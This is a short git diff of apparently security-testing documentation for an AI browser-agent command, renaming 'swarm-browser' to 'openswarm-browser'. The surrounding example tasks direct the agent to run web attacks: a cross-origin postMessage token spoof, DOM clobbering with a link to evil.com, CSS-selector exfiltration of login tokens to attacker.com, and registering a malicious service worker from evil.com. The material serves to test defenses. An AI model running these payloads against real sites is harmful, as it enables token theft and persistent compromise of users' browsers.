@@ -234,7 +234,7 @@ The headed browser opens both the target page and an attacker-controlled iframe 
 
 ```bash
 # Test if target page accepts postMessage from any origin
-swarm-browser \
+openswarm-browser \
   "Task: Open https://target.com/page in one tab. Then open an attacker page that contains \
    an iframe pointing to https://target.com/page and sends postMessage({type:'auth', \
    token:'ATTACKER_TOKEN'}, '*'). Check if the target page accepts the message and what data \
@@ -245,7 +245,7 @@ swarm-browser \
 
 ```bash
 # Inject HTML that clobbers window globals and verify in browser
-swarm-browser \
+openswarm-browser \
   "Task: Go to https://target.com/profile. Inject <a id="config" href="https://evil.com"> \
    into the bio field. Then reload the page and check if window.config.href is now \
    'https://evil.com' instead of the legitimate value. Report whether clobbering succeeded."
@@ -255,7 +255,7 @@ swarm-browser \
 
 ```bash
 # Test CSS injection token leak (requires attacker-controlled CSS)
-swarm-browser \
+openswarm-browser \
   "Task: Go to https://target.com/login. Inject the CSS exfil stylesheet that uses \
    input[value^='x'] selectors with background-image URLs to attacker.com. Then check if \
    HTTP requests for each token character arrive at the attacker server. Report which \
@@ -266,7 +266,7 @@ swarm-browser \
 
 ```bash
 # Check if malicious SW can be registered
-swarm-browser \
+openswarm-browser \
   "Task: Go to https://target.com. Open the browser console and try to register a service \
    worker from 'https://evil.com/malicious-sw.js' with scope='/'. Report if registration \
    succeeds or fails, and what error messages appear."
